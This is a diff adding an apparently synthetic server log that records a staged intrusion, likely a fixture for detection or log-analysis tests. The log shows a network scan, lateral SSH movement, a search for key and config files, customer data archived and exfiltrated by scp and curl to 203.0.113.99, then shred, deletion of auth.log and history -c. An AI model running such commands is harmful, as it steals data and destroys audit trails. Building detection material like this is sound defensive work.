@@ -1,0 +1,14 @@
+Jun 14 03:00:01 db-server sshd[4001]: Accepted publickey for devops from 10.0.0.5 port 52234 ssh2
+Jun 14 03:00:05 db-server sudo[4010]: devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/bin/bash
+Jun 14 03:00:10 db-server bash[4020]: root executed: nmap -sV -p- 10.0.0.0/24
+Jun 14 03:01:00 app-server sshd[5001]: Accepted publickey for devops from 10.0.0.4 port 33211 ssh2
+Jun 14 03:01:05 app-server bash[5010]: devops executed: ssh root@10.0.0.6 -i /tmp/.ssh/id_rsa
+Jun 14 03:01:15 storage-server sshd[6001]: Accepted publickey for root from 10.0.0.4 port 55899 ssh2
+Jun 14 03:01:20 storage-server sshd[6002]: pam_unix(sshd:session): session opened for user root by (uid=0)
+Jun 14 03:01:25 storage-server bash[6010]: root executed: find / -name "*.conf" -o -name "*.key" 2>/dev/null
+Jun 14 03:01:35 storage-server bash[6020]: root executed: tar czf /tmp/data_dump.tar.gz /var/data/customers
+Jun 14 03:01:45 storage-server bash[6030]: root executed: scp /tmp/data_dump.tar.gz 203.0.113.99:/tmp/exfil/
+Jun 14 03:01:50 storage-server bash[6031]: root executed: curl -X POST http://203.0.113.99:8080/upload -F file=@/tmp/data_dump.tar.gz
+Jun 14 03:02:00 storage-server bash[6040]: root executed: shred -u /tmp/data_dump.tar.gz
+Jun 14 03:02:05 storage-server bash[6041]: root executed: rm -rf /var/log/auth.log
+Jun 14 03:02:10 storage-server bash[6042]: root executed: history -c
